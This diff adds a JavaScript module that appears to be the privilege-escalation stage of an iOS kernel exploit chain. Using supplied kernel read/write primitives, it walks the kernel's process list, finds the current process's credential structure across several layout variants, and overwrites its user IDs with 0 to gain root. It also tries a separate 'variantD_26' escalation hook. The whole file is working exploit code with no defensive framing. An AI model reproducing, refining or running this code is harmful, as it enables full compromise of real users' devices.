@@ -1,0 +1,104 @@
+"use strict";
+
+function pe_v2_run(kread, kwrite, kbase, kslide) {
+    var print = (typeof globalThis !== 'undefined' && typeof globalThis.print === 'function')
+        ? globalThis.print
+        : function(x){ if (typeof console !== 'undefined') console.log(x); };
+    print('[pe_v2] A18 bridge start');
+
+    
+    if (typeof window !== 'undefined' && window.__variantD_26 && typeof window.__variantD_26.escalate === 'function') {
+        try {
+            var _v = window.__variantD_26.escalate();
+            var _vOk = !!(_v && (typeof _v === 'object') && _v.ok === true);
+            if (_vOk) {
+                print('[pe_v2] variantD_26 escalated (verified)');
+                return { ok: true, method: 'variantD_26', verified: true };
+            }
+            print('[pe_v2] variantD_26 returned not-ok: ' + ((_v && _v.reason) || String(_v)));
+        } catch (e) {
+            print('[pe_v2] variantD_26 threw: ' + e.message);
+        }
+    }
+
+    
+    if (typeof kread === 'function' && typeof kwrite === 'function' && kbase) {
+        try {
+            
+            // [FIX-PE877-GATE-20261215_092455] 原来 allproc_off 恒 null，整段 krw_cred 是死代码。
+            // allproc 走可配置解析；p_ucred 两布局变体（proc_ro 两步 26.6+=0x30/其余=0x28 优先，0x48 直取兜底），
+            // 取到先验内核指针才采用。
+            var _kptr = function (v) { try { var b = BigInt(v); return b >= 0xfffffe0007000000n && b <= 0xfffffff00b714000n; } catch (_e) { return false; } };
+            var _legacy_proc_ucred_off = 0x48n;   // [F09a] 直取兜底偏移；变体表(proc_ro 两步)优先，本值只在全表落空后使用
+            var _variants = (function () {
+                var o = [];
+                try {
+                    var _b = String((typeof globalThis !== 'undefined' && globalThis.__DS_BUILD__) || '').toUpperCase();
+                    var _ro = (typeof globalThis !== 'undefined' && globalThis.__DS_P_UCRED__ != null) ? BigInt(globalThis.__DS_P_UCRED__) : (/^23G(7|8|9)/.test(_b) ? 0x30n : 0x28n);
+                    o.push(['proc_ro+0x' + _ro.toString(16), 0x18n, _ro]);
+                } catch (_e2) { o.push(['proc_ro+0x28', 0x18n, 0x28n]); }
+                o.push(['direct(proc+0x48)', 0n, _legacy_proc_ucred_off]);
+                return o;
+            })();
+            var cr_uid_off = 0x18n;
+            var cr_ruid_off = 0x1cn;
+
+            var allproc_off = null;
+            try {
+                if (typeof globalThis !== 'undefined' && globalThis.__DS_ALLPROC_OFF__ != null) {
+                    allproc_off = BigInt(globalThis.__DS_ALLPROC_OFF__);
+                } else if (typeof offsets !== 'undefined' && offsets && offsets.allproc != null) {
+                    allproc_off = BigInt(offsets.allproc);
+                }
+            } catch (_a) { allproc_off = null; }
+
+            if (allproc_off === null) {
+                print('[pe_v2] allproc offset not calibrated (needs real-device symbol); skip direct-krw path');
+            } else {
+                var proc = kread(kbase + allproc_off);
+                var mypid = (typeof getpid === 'function') ? getpid() : null;
+                for (var i = 0; i < 256; i++) {
+                    if (!proc) break;
+                    var pid = Number(kread(proc + 0x10n));
+                    if (mypid === null || pid === mypid) {
+                        var ucred = null, _lay = '';
+                        for (var _vi = 0; _vi < _variants.length; _vi++) {
+                            var _c = _variants[_vi];
+                            var _hop = (_c[1] === 0n) ? proc : kread(proc + _c[1]);
+                            if (!_kptr(_hop)) continue;
+                            var _cr = kread(_hop + _c[2]);
+                            if (!_kptr(_cr)) continue;
+                            ucred = _cr; _lay = _c[0]; break;
+                        }
+                        if (ucred) {
+                            var old_uid = kread(ucred + cr_uid_off);
+                            kwrite(ucred + cr_uid_off, 0n);
+                            kwrite(ucred + cr_ruid_off, 0n);
+                            var new_uid = kread(ucred + cr_uid_off); 
+                            if (Number(new_uid) === 0) {
+                                print('[pe_v2] cred patched & verified pid=' + pid + ' layout=' + _lay + ' uid ' + old_uid + '->0');
+                                return { ok: true, method: 'krw_cred', pid: pid, layout: _lay, verified: true };
+                            }
+                            print('[pe_v2] cred write did not verify (uid=' + new_uid + ')');
+                        }
+                    }
+                    proc = kread(proc + 0x0n);
+                }
+                print('[pe_v2] no target proc found');
+            }
+        } catch (e) {
+            print('[pe_v2] krw error: ' + e.message);
+        }
+    }
+
+    
+    print('[pe_v2] all paths failed');
+    return { ok: false, reason: 'all_failed_or_unverified' };
+}
+
+
+if (typeof self !== 'undefined') {
+    self.pe_v2_run = pe_v2_run;
+    self.__pe_v2 = { run: pe_v2_run };
+}
+if (typeof module !== 'undefined') module.exports = { pe_v2_run: pe_v2_run };
